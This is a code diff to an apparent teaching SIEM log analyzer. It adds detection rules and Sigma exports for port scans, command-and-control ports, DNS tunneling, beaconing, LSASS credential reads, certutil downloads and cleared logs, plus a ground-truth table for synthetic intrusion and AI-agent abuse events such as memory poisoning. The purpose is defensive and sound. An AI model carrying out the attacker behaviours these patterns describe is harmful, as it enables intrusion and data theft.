+      tech:['T1046','Network Service Discovery',ATT('T1046')],
+      what:`One address knocked on many ports in a short time. That is how scanning tools find which services are listening.`,
+      why:internal?`The scan came from inside the network. An internal machine scanning its neighbors often means an attacker already controls it and is looking for the next target (lateral movement).`:`Internet scanning is constant and mostly automated, but it shows what attackers can see from outside.`,
+      next:internal?`Find which machine owns ${ip} and what was running on it, and check what ${dst} exposes. Check the Windows and Sysmon logs from that host around the same time.`:`Check whether any connection from this address was allowed. Close ports that do not need to be reachable from the internet.`});}});
+  const BADP=new Set([4444,1337,31337,6666,6667,5555,12345,54321,9001,2222]);
+  add({rule:'fw-nonstd-port',sev:'high',title:'Outbound connection on a port used by attack tools',summary:'An internal machine was allowed to connect to an internet address on a port such as 4444, which is the default for common attack tools.',
+    ids:FW.filter(x=>x.e.action!=='block'&&x.e.dport&&BADP.has(x.e.dport)&&isPrivIP(x.e.ip)&&x.e.dst&&!isPrivIP(x.e.dst)).map(x=>x.i),
+    tech:['T1571','Non-Standard Port',ATT('T1571')],
+    what:`A machine inside the network opened a connection to the internet on a port that normal software rarely uses. Port 4444, for example, is the default listener for Metasploit.`,
+    why:`Command-and-control traffic often uses unusual ports. The firewall allowed it, so the connection probably worked.`,
+    next:`Identify the internal machine and the process that made the connection (Sysmon event 3). Block outbound traffic to that address and consider allowing only the ports the business needs.`});
+  // DNS
+  const DNS=E.filter(x=>x.e.query&&x.e.ts);
+  const base=q=>{const l=String(q).toLowerCase().split('.').filter(Boolean);return l.slice(-2).join('.');};
+  const longLabel=q=>Math.max(...String(q).split('.').map(l=>l.length));
+  byKey(DNS.filter(x=>longLabel(x.e.query)>=30&&!trusted(x)),x=>base(x.e.query)).forEach((list,dom)=>{if(list.length>=10)add({rule:'dns-tunnel',sev:'high',title:`Possible DNS tunneling to ${dom}`,summary:`${list.length} lookups of ${dom} with very long, random-looking subdomains (up to ${Math.max(...list.map(x=>longLabel(x.e.query)))} characters).`,ids:list.map(x=>x.i),
+    tech:['T1071.004','Application Layer Protocol: DNS',ATT('T1071.004')],
+    what:`A machine looked up many names under one domain, each starting with a long string of letters and numbers. Normal names are short and reused.`,
+    why:`Malware can hide stolen data or commands inside DNS lookups, because DNS is almost always allowed out of a network. Each long subdomain can carry a piece of a file.`,
+    next:`Find which machine made the lookups and block the domain. Decode one subdomain (it is often hexadecimal or Base32) to see what was sent.`});});
+  const ent=t=>{const c={};for(const ch of t)c[ch]=(c[ch]||0)+1;return Object.values(c).reduce((a,n)=>a-n/t.length*Math.log2(n/t.length),0);};
+  byKey(DNS.filter(x=>{const l=String(x.e.query).toLowerCase().split('.').filter(Boolean);const sld=l.length>=2?l[l.length-2]:'';return sld.length>=12&&ent(sld)>=3.3&&/\d/.test(sld)&&!trusted(x);}),x=>x.e.ip||'unknown').forEach((list,ip)=>{
+    const doms=new Set(list.map(x=>x.e.query));if(doms.size>=8)add({rule:'dga',sev:'medium',title:`Random-looking domain lookups from ${ip}`,summary:`${doms.size} different random-looking domains were looked up, for example ${[...doms].slice(0,3).join(', ')}.`,ids:list.map(x=>x.i),
+      tech:['T1568.002','Dynamic Resolution: Domain Generation Algorithms',ATT('T1568.002')],
+      what:`A machine asked for many domain names that look like random strings. Some malware generates hundreds of such names a day and tries them until one answers.`,
+      why:`This lets the malware find its command server even after defenders block known addresses. Most of the names do not exist, so the lookups often fail.`,
+      next:`Check which domain finally resolved; that is likely the live command server. Look for the process making the lookups (Sysmon event 22) and isolate the machine.`});});
+  byKey(DNS.filter(x=>!trusted(x)),x=>(x.e.ip||'?')+'|'+base(x.e.query)).forEach((list,k)=>{if(list.length<8)return;list.sort((a,b)=>a.e.ts-b.e.ts);
+    const gaps=list.slice(1).map((x,i)=>(x.e.ts-list[i].e.ts)/1000).filter(g=>g>0);if(gaps.length<7)return;
+    const mean=gaps.reduce((a,b)=>a+b,0)/gaps.length,sd=Math.sqrt(gaps.reduce((a,b)=>a+(b-mean)**2,0)/gaps.length);
+    if(mean>=10&&mean<=3600&&sd/mean<0.15){const [ip,dom]=k.split('|');add({rule:'dns-beacon',sev:'medium',title:`Regular check-ins from ${ip} to ${dom}`,summary:`${list.length} lookups of ${dom} about every ${Math.round(mean)} seconds, with almost no variation.`,ids:list.map(x=>x.i),
+      tech:['T1071.004','Application Layer Protocol: DNS',ATT('T1071.004')],
+      what:`A machine contacted the same domain at a steady rhythm, like a clock. People do not browse that regularly; programs do.`,
+      why:`Malware "beacons" to its command server at fixed intervals to ask for instructions. Legitimate software (update checks, backups, monitoring) also beacons, so this rule needs tuning.`,
+      next:`Decide whether the domain belongs to a known service. If it does, add it to Trusted sources. If not, find the process behind it and check the firewall log for the matching connections.`});}});
   applyCustom(E,add,S.lab?(S.lab.customRules||[]):S.customRules.filter(r=>r.enabled!==false));
   const order={critical:0,high:1,medium:2,low:3};F.sort((a,b)=>order[a.sev]-order[b.sev]||b.ids.length-a.ids.length);
   S.findings=F;S.flagged=new Set(F.flatMap(f=>f.ids));
@@ -625,7 +783,7 @@ function stamp(){return new Date().toISOString().slice(0,16).replace(/[:T]/g,'-'
 function reportMd(){
   const lines=[`# Log analysis report`,``,`Generated by Open SOC SIEM Log Analyzer on ${new Date().toISOString().slice(0,10)}`,``,`Files: ${S.files.join(', ')}`,`Events parsed: ${S.events.length}`,``,`## Findings (${S.findings.length})`,``];
   S.findings.forEach((f,k)=>{lines.push(`### ${k+1}. [${f.sev.toUpperCase()}] ${f.title}`,``,f.summary,``,(f.tech[2]?`- MITRE: ${f.tech[0]} ${f.tech[1]} (${f.tech[2]})`:`- Technique: ${f.tech[0]} ${f.tech[1]}${f.custom?' (instructor-defined rule)':''}`),`- Evidence events: ${f.ids.length}`,``,`**What happened.** ${f.what}`,``,`**Why it matters.** ${f.why}`,``,`**What to check next.** ${f.next}`,``,'```',...f.ids.slice(0,5).map(i=>S.events[i].raw),'```',``);});
-  lines.push(`Rule settings: brute force ${S.p.bf} fails / ${S.p.bfw}s; web scan ${S.p.nf} 404s / ${S.p.nfw}s.`);return lines.join('\n')+'\n';}
+  lines.push(`Rule settings: brute force ${S.p.bf} fails / ${S.p.bfw}s; web scan ${S.p.nf} 404s / ${S.p.nfw}s; port scan ${S.p.ps} ports / ${S.p.psw}s.`);return lines.join('\n')+'\n';}
 function reportHtml(){
   const d=chartData(),ts=S.events.map(e=>e.ts).filter(Boolean).sort((a,b)=>a-b);
   const css=`body{font:15px/1.55 'IBM Plex Sans',system-ui,sans-serif;color:#16191c;background:#fff;margin:0}main{max-width:960px;margin:0 auto;padding:32px 24px}h1{font-size:30px;margin:0 0 4px}h2{font-size:20px;margin:28px 0 10px;border-bottom:1px solid #e1e3e0;padding-bottom:6px}h3{font-size:17px;margin:20px 0 4px}.meta{color:#5b636b}.grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(280px,1fr));gap:18px}.box{border:1px solid #e1e3e0;border-radius:8px;padding:14px}.box h4{margin:0 0 10px;font-size:15px}.bars{display:flex;flex-direction:column;gap:6px}.bar{display:grid;grid-template-columns:9em 1fr auto;gap:8px;align-items:center;font-size:13px}.bars.wide .bar{grid-template-columns:15em 1fr auto}.lab{overflow:hidden;text-overflow:ellipsis;white-space:nowrap}.trk{height:12px;background:#eef0ee;border-radius:3px;overflow:hidden;display:flex}.seg{height:100%}.val{font-weight:600;text-align:right;min-width:2.5em}.sev{display:inline-block;font-size:12px;font-weight:600;padding:1px 8px;border-radius:99px;color:#fff}.critical{background:#c81e3a}.high{background:#c2410c}.medium{background:#a16207}.low{background:#4b5563}pre{background:#f7f7f5;border:1px solid #e1e3e0;border-radius:6px;padding:8px;font:12px 'IBM Plex Mono',monospace;white-space:pre-wrap;word-break:break-all}.f{break-inside:avoid;border-top:1px solid #e1e3e0;padding-top:6px}.btn{font:600 14px sans-serif;padding:10px 16px;border-radius:6px;border:0;background:#0067b8;color:#fff;cursor:pointer}footer{color:#5b636b;font-size:13px;margin-top:32px}@media print{.btn{display:none}main{padding:0}}`;
@@ -639,8 +797,8 @@ function reportHtml(){
 <h2>Summary</h2><p><b>${S.events.length.toLocaleString()}</b> events from <b>${S.files.length}</b> file${S.files.length>1?'s':''} (${esc(S.files.join(', '))}), covering ${ts.length?esc(fmt(ts[0]))+' to '+esc(fmt(ts.at(-1)))+' UTC':'unknown times'}. <b>${S.findings.length}</b> finding${S.findings.length===1?'':'s'}: ${['critical','high','medium','low'].map(k=>`${S.findings.filter(f=>f.sev===k).length} ${k}`).join(', ')}.</p>
 <h2>Charts</h2><div class="grid">${box('Findings by severity',bars(d.sev,{empty:'No findings.'}))}${box('MITRE techniques detected',bars(d.tech,{wide:true,empty:'None.'}))}${box('Top source IP addresses (red = in a finding)',bars(d.ips,{empty:'None.'}))}${box('Events by log source',bars(d.types))}${d.status.length?box('Web response codes',bars(d.status)):''}</div>
 <h2>Findings</h2>${fx||'<p class="meta">No findings with the rule settings used.</p>'}
-<h2>Rule settings</h2><p>Brute force: ${S.p.bf} failed logins within ${S.p.bfw} s. Web scanning: ${S.p.nf} 404 responses within ${S.p.nfw} s.</p>
-<footer>Open SOC SIEM Log Analyzer. Teaching rules only; confirm findings before acting. Cite: Alozie, C. (2026). Open SOC SIEM (Version 2.3). Zenodo. https://doi.org/10.5281/zenodo.24690993</footer>
+<h2>Rule settings</h2><p>Brute force: ${S.p.bf} failed logins within ${S.p.bfw} s. Web scanning: ${S.p.nf} 404 responses within ${S.p.nfw} s. Port scanning: ${S.p.ps} ports within ${S.p.psw} s.</p>
+<footer>Open SOC SIEM Log Analyzer. Teaching rules only; confirm findings before acting. Cite: Alozie, C. (2026). Open SOC SIEM (Version 2.4). Zenodo. https://doi.org/10.5281/zenodo.24690993</footer>
 </main></body></html>`;}
 document.querySelectorAll('[data-dl]').forEach(b=>b.onclick=()=>{
   if(b.dataset.dl==='sigma'){track('download-sigma','Download sigma');saveFile(`open-soc-siem-rules-${stamp()}.yml`,sigmaYaml(),'application/x-yaml');return;}
@@ -748,7 +906,7 @@ function openLab(lab){
   S.events=[];S.files=[];S.raw=[];S.sel=null;S.ids=null;S.revealed=false;$('#q').value='';$('#clearsel').hidden=true;
   S.lab=lab;S.labAns=lab.questions.map(()=>({tries:0,correct:false,last:''}));
   if(lab.params)Object.assign(S.p,lab.params);
-  [['bf','o-bf'],['bfw','o-bfw'],['nf','o-nf'],['nfw','o-nfw']].forEach(([k,o])=>{$('#p-'+k).value=S.p[k];$('#'+o).textContent=S.p[k];});if($('#p-allow'))$('#p-allow').value=S.p.allow||'';
+  [['bf','o-bf'],['bfw','o-bfw'],['nf','o-nf'],['nfw','o-nfw'],['ps','o-ps'],['psw','o-psw']].forEach(([k,o])=>{$('#p-'+k).value=S.p[k];$('#'+o).textContent=S.p[k];});if($('#p-allow'))$('#p-allow').value=S.p.allow||'';
   lab.files.forEach(f=>ingest(f.name,String(f.text||'')));
   $('#challenge').checked=true;$('#challenge').disabled=true;$('#instructor').hidden=true;
   $('#status').textContent=`Lab opened: ${lab.title} (${S.events.length.toLocaleString()} events from ${S.files.length} file${S.files.length===1?'':'s'}).`;
@@ -792,10 +950,10 @@ const drop=$('#drop');
 drop.addEventListener('drop',e=>loadFiles([...e.dataTransfer.files]));
 $('#file').addEventListener('change',e=>{loadFiles([...e.target.files]);e.target.value='';});
 $('#clear').onclick=()=>{S.events=[];S.files=[];S.raw=[];S.sel=null;S.ids=null;S.revealed=false;$('#q').value='';$('#status').textContent='No logs loaded yet.';$('#clearsel').hidden=true;renderAll();};
-document.querySelectorAll('[data-sample]').forEach(b=>b.onclick=()=>{const k=b.dataset.sample,names={auth:'auth.log',web:'access.log',agent:'agent.jsonl',noise:'busy-server.log'};
-  const ks=k==='all'?['auth','web','agent','noise']:[k];const msgs=ks.map(x=>ingest('sample-'+names[x],SAMPLES[x]()));$('#status').textContent='Loaded '+msgs.join(' · ');track('sample-'+k,'Sample loaded');renderAll();});
+document.querySelectorAll('[data-sample]').forEach(b=>b.onclick=()=>{const k=b.dataset.sample,names={auth:'auth.log',web:'access.log',agent:'agent.jsonl',noise:'busy-server.log',winsec:'windows-security.jsonl',sysmon:'sysmon.jsonl',firewall:'firewall.log',dns:'dns.log'};
+  const ks=k==='all'?['auth','web','agent','noise','winsec','sysmon','firewall','dns']:k==='incident'?['winsec','sysmon','firewall','dns']:[k];const msgs=ks.map(x=>ingest('sample-'+names[x],SAMPLES[x]()));$('#status').textContent='Loaded '+msgs.join(' · ');track('sample-'+k,'Sample loaded');renderAll();});
 $('#challenge').onchange=()=>{S.revealed=false;S.sel=null;S.ids=null;renderAll();};
-[['bf','o-bf'],['bfw','o-bfw'],['nf','o-nf'],['nfw','o-nfw']].forEach(([k,o])=>{const el=$('#p-'+k);el.oninput=()=>{S.p[k]=+el.value;$('#'+o).textContent=el.value;renderAll();};});
+[['bf','o-bf'],['bfw','o-bfw'],['nf','o-nf'],['nfw','o-nfw'],['ps','o-ps'],['psw','o-psw']].forEach(([k,o])=>{const el=$('#p-'+k);el.oninput=()=>{S.p[k]=+el.value;$('#'+o).textContent=el.value;renderAll();};});
 $('#p-allow').oninput=()=>{S.p.allow=$('#p-allow').value;renderAll();};
 $('#tbl tbody').addEventListener('click',ev=>{const tr=ev.target.closest('tr[data-i]');if(!tr)return;S.normSel=+tr.dataset.i;renderNorm();track('normalize-view','Normalization viewed');});
 {const _ra=renderAll;renderAll=function(){_ra();renderTune();renderNorm();};}
@@ -824,7 +982,20 @@ const TRUTH=[
  ['Data theft by the AI agent',e=>/collector\.example\/upload/.test(e.msg)],
  ['AI agent tool misuse',e=>/run_shell/.test(e.msg)],
  ['AI agent privilege escalation',e=>/update_agent_config|role=admin/.test(e.msg)],
- ['AI agent memory poisoning',e=>/memory_write|for all future sessions/.test(e.msg)]];
+ ['AI agent memory poisoning',e=>/memory_write|for all future sessions/.test(e.msg)],
+ ['Remote Desktop login from the internet (203.0.113.80)',e=>e.eid===4624&&e.ip==='203.0.113.80'],
+ ['Malicious Word document started PowerShell',e=>e.eid===1&&/WINWORD\.EXE$/i.test(e.parent||'')],
+ ['Malware download with certutil',e=>e.eid===1&&/certutil/i.test(e.proc||'')],
+ ['Command-and-control traffic to 198.51.100.77',e=>(e.dst==='198.51.100.77')&&e.ip==='10.0.20.15'],
+ ['Random-looking domain lookups (DGA)',e=>e.type==='dns'&&e.ip==='10.0.20.15'&&/^[a-z0-9]{14}\.example$/.test(e.query||'')],
+ ['DNS tunneling to cdn-sync.example',e=>/cdn-sync\.example$/.test(e.query||'')],
+ ['Password theft from LSASS memory',e=>e.eid===10&&/rundll32/i.test(e.msg)],
+ ['Internal port scan from WS-FIN-07',e=>e.type==='firewall'&&e.ip==='10.0.20.15'&&e.dst==='10.0.20.5'],
+ ['Password guessing against FILESRV01',e=>e.eid===4625&&e.ip==='10.0.20.15'],
+ ['Login with the stolen it_admin password',e=>e.eid===4624&&e.ip==='10.0.20.15'],
+ ['Backdoor admin account helpdesk_svc',e=>/helpdesk_svc/.test(e.msg)],
+ ['Malicious service WinUpdateSvc',e=>/WinUpdateSvc/.test(e.msg)],
+ ['Security log cleared',e=>e.eid===1102]];
 const isSample=e=>/^sample-/.test(e.file);
 const isAttack=e=>isSample(e)&&TRUTH.some(t=>t[1](e));
 function tuneEval(){
@@ -860,6 +1031,15 @@ const NORMF=[['@timestamp','Time',e=>e.ts?e.ts.toISOString():null,'When it happe
  ['url.path','URL path',e=>e.path||null,'Web logs only: the page that was requested'],
  ['http.response.status_code','Status code',e=>e.status||null,'Web logs only: 200 found, 404 not found, 500 error'],
  ['user_agent.original','User agent',e=>e.ua||null,'Web logs only: the software that sent the request'],
+ ['event.code','Event ID',e=>e.eid!=null?e.eid:null,'Windows and Sysmon logs: the number that says what kind of event this is'],
+ ['process.executable','Process',e=>e.proc||null,'Windows and Sysmon logs: the program that ran'],
+ ['process.parent.executable','Parent process',e=>e.parent||null,'Windows and Sysmon logs: the program that started it'],
+ ['process.command_line','Command line',e=>e.cmd||null,'Windows and Sysmon logs: the full command, with its options'],
+ ['event.action','Firewall action',e=>e.action||null,'Firewall logs: allow or block'],
+ ['network.transport','Protocol',e=>e.proto||null,'Firewall logs: TCP, UDP and so on'],
+ ['destination.ip','Destination IP',e=>e.dst||null,'Firewall and Sysmon logs: where the connection went'],
+ ['destination.port','Destination port',e=>e.dport||null,'Firewall and Sysmon logs: which service was contacted (443 web, 22 SSH, 3389 Remote Desktop)'],
+ ['dns.question.name','DNS query',e=>e.query||null,'DNS logs: the name the machine looked up'],
  ['message','Message',e=>e.msg,'The event text that rules search']];
 function renderNorm(){const box=$('#norm');if(!box)return;
   if(!S.events.length){box.innerHTML='<p class="empty">Load logs to see how a line is normalized.</p>';return;}
@@ -906,6 +1086,30 @@ function sigmaYaml(){const p=S.p,D=[];
   D.push({title:'AI agent memory poisoning',desc:'Content was written to an agent\'s long-term memory as a standing instruction. MITRE ATLAS AML.T0080.000 (AI Agent Context Poisoning: Memory).',refs:['https://atlas.mitre.org/techniques/AML.T0080.000'],ls:AGENT,det:"selection_tool:\n  tool:\n    - 'memory_write'\n    - 'save_memory'\n    - 'update_memory'\nselection_text:\n  message|contains:\n    - 'remember this'\n    - 'for all future sessions'\ncondition: 1 of selection_*",tags:['attack.persistence'],fp:['Users deliberately saving their own preferences'],level:'high'});
   D.push({title:'Encoded PowerShell command',desc:'PowerShell ran with a Base64-encoded command.',refs:[ATTREF('T1059.001')],ls:PROC,det:"selection:\n  Image|endswith: '\\powershell.exe'\n  CommandLine|contains:\n    - ' -enc '\n    - ' -EncodedCommand '\ncondition: selection",tags:['attack.execution','attack.t1059.001'],fp:['Some administration and deployment tools'],level:'high'});
   D.push({title:'Shadow copy deletion (ransomware behavior)',desc:'Windows backups were deleted, a common first step of ransomware.',refs:[ATTREF('T1490')],ls:PROC,det:"selection:\n  CommandLine|contains|all:\n    - 'vssadmin'\n    - 'delete'\n    - 'shadows'\ncondition: selection",tags:['attack.impact','attack.t1490'],level:'critical'});
+
+  // ---- v2.4: Windows Security, System and Sysmon
+  const WSEC={product:'windows',service:'security'},WSYS={product:'windows',service:'system'},FWLS={category:'firewall'},DNSLS={category:'dns'};
+  const PRIV=["'10.0.0.0/8'","'172.16.0.0/12'","'192.168.0.0/16'","'127.0.0.0/8'"].join('\n    - ');
+  D.push({name:'oss_win_failed_logon',title:'Windows failed logon',desc:'One failed Windows logon (event 4625). Used by the correlation rules below.',ls:WSEC,det:"selection:\n  EventID: 4625\ncondition: selection",tags:['attack.credential_access','attack.t1110'],level:'low'});
+  D.push({title:'Windows brute force from one source',desc:`${p.bf} or more failed Windows logons from one source address within ${p.bfw} seconds.`,refs:[ATTREF('T1110')],tags:['attack.credential_access','attack.t1110'],corr:{type:'event_count',rules:['oss_win_failed_logon'],group:['IpAddress'],span:p.bfw,cond:[`gte: ${p.bf}`]},level:'high'});
+  D.push({name:'oss_win_successful_logon',title:'Windows successful logon',desc:'A successful Windows logon (event 4624). Used by the correlation rule below.',ls:WSEC,det:"selection:\n  EventID: 4624\ncondition: selection",tags:['attack.initial_access','attack.t1078'],level:'informational'});
+  D.push({title:'Windows logon succeeded after repeated failures',desc:'Failed logons followed by a successful logon from the same source address.',refs:[ATTREF('T1078')],tags:['attack.initial_access','attack.t1078'],corr:{type:'temporal_ordered',rules:['oss_win_failed_logon','oss_win_successful_logon'],group:['IpAddress'],span:Math.max(p.bfw,600),cond:['gte: 2']},level:'critical'});
+  D.push({title:'Remote Desktop logon from a public address',desc:'A successful logon of type 10 (Remote Desktop) from an address outside private ranges.',refs:[ATTREF('T1021.001')],ls:WSEC,det:`selection:\n  EventID: 4624\n  LogonType: 10\nfilter_private:\n  IpAddress|cidr:\n    - ${PRIV}\ncondition: selection and not filter_private`,tags:['attack.lateral_movement','attack.t1021.001'],fp:['Remote staff connecting without a VPN'],level:'high'});
+  D.push({title:'Windows local account created',desc:'A user account was created (event 4720).',refs:[ATTREF('T1136.001')],ls:WSEC,det:"selection:\n  EventID: 4720\ncondition: selection",tags:['attack.persistence','attack.t1136.001'],fp:['Planned account creation by administrators'],level:'medium'});
+  D.push({title:'Account added to an administrators group',desc:'A member was added to a privileged group (events 4728, 4732, 4756).',refs:[ATTREF('T1098')],ls:WSEC,det:"selection:\n  EventID:\n    - 4728\n    - 4732\n    - 4756\n  TargetUserName|contains: 'Admin'\ncondition: selection",tags:['attack.persistence','attack.t1098'],fp:['Approved administrator changes'],level:'high'});
+  D.push({title:'Security event log cleared',desc:'The Windows Security log was cleared (event 1102).',refs:[ATTREF('T1070.001')],ls:WSEC,det:"selection:\n  EventID: 1102\ncondition: selection",tags:['attack.defense_evasion','attack.t1070.001'],level:'critical'});
+  D.push({title:'System event log cleared',desc:'The Windows System log was cleared (event 104).',refs:[ATTREF('T1070.001')],ls:WSYS,det:"selection:\n  EventID: 104\n  Provider_Name: 'Microsoft-Windows-Eventlog'\ncondition: selection",tags:['attack.defense_evasion','attack.t1070.001'],level:'high'});
+  D.push({title:'New Windows service installed',desc:'A service was installed (event 7045).',refs:[ATTREF('T1543.003')],ls:WSYS,det:"selection:\n  EventID: 7045\n  Provider_Name: 'Service Control Manager'\ncondition: selection",tags:['attack.persistence','attack.t1543.003'],fp:['Software installation and updates'],level:'medium'});
+  D.push({title:'Scheduled task created',desc:'A scheduled task was created (event 4698).',refs:[ATTREF('T1053.005')],ls:WSEC,det:"selection:\n  EventID: 4698\ncondition: selection",tags:['attack.persistence','attack.t1053.005'],fp:['Software installation and administration'],level:'medium'});
+  D.push({title:'Office application started a command shell',desc:'Word, Excel, PowerPoint or Outlook launched a shell or script host.',refs:[ATTREF('T1204.002')],ls:PROC,det:"selection:\n  ParentImage|endswith:\n    - '\\WINWORD.EXE'\n    - '\\EXCEL.EXE'\n    - '\\POWERPNT.EXE'\n    - '\\OUTLOOK.EXE'\n    - '\\ONENOTE.EXE'\n    - '\\MSACCESS.EXE'\n  Image|endswith:\n    - '\\cmd.exe'\n    - '\\powershell.exe'\n    - '\\pwsh.exe'\n    - '\\wscript.exe'\n    - '\\cscript.exe'\n    - '\\mshta.exe'\n    - '\\rundll32.exe'\n    - '\\regsvr32.exe'\n    - '\\certutil.exe'\n    - '\\bitsadmin.exe'\ncondition: selection",tags:['attack.execution','attack.t1204.002'],level:'high'});
+  D.push({title:'File download with a built-in Windows tool',desc:'certutil or bitsadmin used to download a file.',refs:[ATTREF('T1105')],ls:PROC,det:"selection_certutil:\n  Image|endswith: '\\certutil.exe'\n  CommandLine|contains: 'urlcache'\nselection_bitsadmin:\n  Image|endswith: '\\bitsadmin.exe'\n  CommandLine|contains: '/transfer'\ncondition: 1 of selection_*",tags:['attack.command_and_control','attack.t1105'],level:'high'});
+  D.push({title:'LSASS memory read by an unexpected process',desc:'A process opened lsass.exe with memory-reading rights (Sysmon event 10).',refs:[ATTREF('T1003.001')],ls:{category:'process_access',product:'windows'},det:"selection:\n  TargetImage|endswith: '\\lsass.exe'\n  GrantedAccess:\n    - '0x1010'\n    - '0x1410'\n    - '0x1438'\n    - '0x143a'\n    - '0x1fffff'\nfilter_known:\n  SourceImage|endswith:\n    - '\\MsMpEng.exe'\n    - '\\wininit.exe'\n    - '\\csrss.exe'\ncondition: selection and not filter_known",tags:['attack.credential_access','attack.t1003.001'],fp:['Security and backup products'],level:'critical'});
+  D.push({title:'Script engine connected to a public address',desc:'PowerShell, rundll32, mshta or a similar program made an outbound network connection (Sysmon event 3).',refs:[ATTREF('T1071.001')],ls:{category:'network_connection',product:'windows'},det:`selection:\n  Image|endswith:\n    - '\\powershell.exe'\n    - '\\pwsh.exe'\n    - '\\rundll32.exe'\n    - '\\regsvr32.exe'\n    - '\\mshta.exe'\n    - '\\certutil.exe'\nfilter_private:\n  DestinationIp|cidr:\n    - ${PRIV}\ncondition: selection and not filter_private`,tags:['attack.command_and_control','attack.t1071.001'],fp:['Administrative scripts that call cloud services'],level:'high'});
+  // ---- v2.4: firewall and DNS
+  D.push({name:'oss_fw_connection',title:'Firewall connection attempt',desc:'Any firewall connection record. Used by the port-scan correlation rule below.',ls:FWLS,det:"selection:\n  dst_port|exists: true\ncondition: selection",tags:['attack.discovery','attack.t1046'],level:'informational'});
+  D.push({title:'Port scan from one source',desc:`${p.ps} or more different destination ports on one host, from one source, within ${p.psw} seconds.`,refs:[ATTREF('T1046')],tags:['attack.discovery','attack.t1046'],corr:{type:'value_count',rules:['oss_fw_connection'],group:['src_ip','dst_ip'],span:p.psw,cond:['field: dst_port',`gte: ${p.ps}`]},fp:['Authorized vulnerability scanners'],level:'medium'});
+  D.push({title:'Outbound connection on a port used by attack tools',desc:'Allowed outbound traffic to a public address on ports such as 4444 or 1337.',refs:[ATTREF('T1571')],ls:FWLS,det:`selection:\n  dst_port:\n    - 4444\n    - 1337\n    - 31337\n    - 6666\n    - 6667\n    - 5555\n    - 12345\n    - 54321\n    - 9001\nfilter_private:\n  dst_ip|cidr:\n    - ${PRIV}\ncondition: selection and not filter_private`,tags:['attack.command_and_control','attack.t1571'],level:'high'});
+  D.push({title:'Very long DNS subdomain (possible tunneling)',desc:'A DNS query with a label of 30 or more characters. Correlate by domain before alerting.',refs:[ATTREF('T1071.004')],ls:DNSLS,det:"selection:\n  query|re: '^[^.]{30,}\\.'\ncondition: selection",tags:['attack.command_and_control','attack.t1071.004'],fp:['Content delivery networks and security products that encode data in DNS names'],level:'medium'});
   const FIELD={any:'keywords',message:'message',ip:'src_ip',user:'user',type:'event.dataset',file:'log.file.path'};
   S.customRules.filter(r=>r.enabled!==false).forEach(r=>{const base='oss_custom_'+r.id,tid=r.techId||r.tid||'',rx=!!(r.isRegex||r.regex),grp=r.groupBy||r.group;
     const tag=/^T\d/i.test(tid)?['attack.'+tid.toLowerCase()]:[];
@@ -915,7 +1119,7 @@ function sigmaYaml(){const p=S.p,D=[];
     if(r.kind==='threshold'){D.push({name:base,title:r.name+' (single event)',desc,ls:{product:'custom'},det,tags:tag,level:'informational'});
       D.push({title:r.name,desc:`${r.n} or more matching events from one ${grp==='user'?'user':'source'} within ${r.win} seconds.`,tags:tag,corr:{type:'event_count',rules:[base],group:[grp==='user'?'user':'src_ip'],span:r.win,cond:[`gte: ${r.n}`]},level:r.sev==='critical'?'critical':r.sev});}
     else D.push({title:r.name,desc,ls:{product:'custom'},det,tags:tag,level:r.sev});});
-  return `# Open SOC SIEM detection rules exported as Sigma (https://sigmahq.io)\n# Teaching rules: review, map field names to your SIEM, and test before any production use.\n# Threshold rules use Sigma correlation rules (Sigma specification 2.0).\n# Generated ${new Date().toISOString()} from Open SOC SIEM.\n---\n`+D.map(sigDoc).join('\n---\n')+'\n';
+  return `# Open SOC SIEM detection rules exported as Sigma (https://sigmahq.io)\n# Teaching rules: review, map field names to your SIEM, and test before any production use.\n# Threshold rules use Sigma correlation rules (Sigma specification 2.0).\n# Two Open SOC SIEM detections are not exported because Sigma cannot express them: random-looking domains (DGA, needs an entropy score) and regular DNS check-ins (beaconing, needs timing statistics).\n# Generated ${new Date().toISOString()} from Open SOC SIEM.\n---\n`+D.map(sigDoc).join('\n---\n')+'\n';
 }
 
 /* ---------- sample logs (synthetic; RFC 5737 documentation IPs) ---------- */
@@ -923,7 +1127,73 @@ function rng(seed){return()=>{seed|=0;seed=seed+0x6D2B79F5|0;let t=Math.imul(see
 const MN=['Jan','Feb','Mar','Apr','May','Jun','Jul','Aug','Sep','Oct','Nov','Dec'];
 const sys=d=>`${MN[d.getMonth()]} ${String(d.getDate()).padStart(2,' ')} ${d.toTimeString().slice(0,8)}`;
 const webT=d=>{const p=n=>String(n).padStart(2,'0');return `${p(d.getUTCDate())}/${MN[d.getUTCMonth()]}/${d.getUTCFullYear()}:${p(d.getUTCHours())}:${p(d.getUTCMinutes())}:${p(d.getUTCSeconds())} +0000`;};
+
+/* v2.4 multi-source incident: one intrusion seen in Windows Security, Sysmon, firewall and DNS logs.
+   Hosts: WS-FIN-07 (10.0.20.15, user mwilson), FILESRV01 (10.0.20.5), JUMP01, gw01 firewall, dns01.
+   Public addresses come from the RFC 5737 documentation ranges; domains use the reserved .example TLD. */
+function INC(){if(INC.c)return INC.c;const r=rng(31),W=[],SY=[],FWL=[],D=[];
+  const at=(h,m,s=0)=>new Date(Date.UTC(YEAR,10,21,h,m,s)); // fixed UTC times, so the timeline reads the same in every time zone
+  const win=(d,o)=>W.push(JSON.stringify(Object.assign({TimeCreated:d.toISOString(),Channel:'Security'},o)));
+  const sm=(d,o)=>SY.push(JSON.stringify(Object.assign({TimeCreated:d.toISOString(),Channel:'Microsoft-Windows-Sysmon/Operational'},o)));
+  const ufw=(d,host,act,src,dst,proto,spt,dpt,out)=>FWL.push({d,l:`${sys(d)} ${host} kernel: [${(80000+r()*9000).toFixed(6)}] [UFW ${act}] IN=${out?'eth1':'eth0'} OUT=${out?'eth0':''} SRC=${src} DST=${dst} LEN=60 TOS=0x00 PREC=0x00 TTL=${out?127:52} ID=${r()*65535|0} DF PROTO=${proto} SPT=${spt} DPT=${dpt} WINDOW=64240 RES=0x00 SYN URGP=0`});
+  const dq=(d,q,ip)=>D.push({d,l:`${sys(d)} dns01 dnsmasq[812]: query[A] ${q} from ${ip}`});
+  const dr=(d,q,ans)=>D.push({d,l:`${sys(d)} dns01 dnsmasq[812]: reply ${q} is ${ans}`});
+  const add=(d,s)=>new Date(+d+s*1000);
+  const ws=['10.0.20.30','10.0.20.31','10.0.20.33','10.0.20.36','10.0.20.38','10.0.20.41','10.0.20.44'],people=['akim','bsantos','cnguyen','dpatel','eobi','fmensah','gtan'];
+  const doms=['intranet.tei.example','mail.tei.example','www.example.com','cdn.example.net','login.example.org','updates.example.com','news.example.org','files.tei.example'];
+  // ---- normal activity, 07:30 to 11:00
+  let t=at(7,30);
